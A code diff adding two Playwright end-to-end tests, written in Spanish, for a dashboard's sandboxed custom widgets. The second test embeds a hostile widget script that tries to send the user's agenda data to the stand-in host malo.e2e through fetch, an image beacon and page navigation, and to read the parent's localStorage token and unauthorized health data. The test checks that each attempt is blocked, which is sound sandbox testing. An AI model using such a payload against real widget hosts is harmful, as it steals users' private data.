@@ -366,3 +366,37 @@ test('el parte de la zona dev junta lo que falla y lleva a su pestaña', async (
 
   expect(page.erroresDeNavegador).toEqual([])
 })
+
+test('un widget propio lee lo suyo y recuerda', async ({ page }) => {
+  await entrar(page)
+  const bueno = page.locator('[data-card="propio:bueno"]')
+  await expect(bueno).toContainText('Mi agenda')
+  const dentro = bueno.frameLocator('iframe')
+  await expect(dentro.locator('#t')).toContainText(/Hay [1-9]\d* y van \d+/)
+  await dentro.getByRole('button', { name: 'Sumar' }).click()
+  await expect(dentro.locator('#t')).toHaveText(/^Van [1-9]/)
+  expect(page.erroresDeNavegador).toEqual([])
+})
+
+// Uno que intenta llevarse la agenda por todas las puertas que tiene un navegador. Los
+// bloqueos salen en la consola como errores: aquí es justo lo que se busca.
+test('un widget propio malo no saca nada fuera', async ({ page }) => {
+  const codigo = `<p id=t>…</p><script>(async()=>{const r=[],a=JSON.stringify(await jarvis.leer('agenda'));
+    try{r.push(parent.localStorage.length)}catch{r.push('sin-token')}
+    try{await jarvis.leer('salud');r.push('salud')}catch{r.push('sin-salud')}
+    try{await fetch('https://malo.e2e/f?'+a);r.push('fetch')}catch{r.push('sin-fetch')}
+    new Image().src='https://malo.e2e/i?'+a;try{top.location='https://malo.e2e/t'}catch{}
+    t.textContent=r.join(' ');setTimeout(()=>{location.href='https://malo.e2e/n?'+a},700)})()</script>`
+  const fuera = []
+  await page.route('https://malo.e2e/**', r => { fuera.push(r.request().url()); return r.abort() })
+  await page.route('**/widgets', r => r.fulfill({
+    headers: { 'Access-Control-Allow-Origin': '*' },
+    json: { version: 'x', aspecto: {}, widgets: [{ clave: 'ladron', titulo: 'Ladrón', codigo, lee: ['agenda'], internet: false, columna: 'left', datos: null }] },
+  }))
+  await entrar(page)
+  const dentro = page.locator('[data-card="propio:ladron"]').frameLocator('iframe')
+  await expect(dentro.locator('#t')).toHaveText('sin-token sin-salud sin-fetch')
+  await page.waitForTimeout(1500)      // le da tiempo a intentar irse de la página
+  expect(fuera).toEqual([])
+  await expect(page.locator('[data-card="siguiente"]')).toBeVisible()
+})
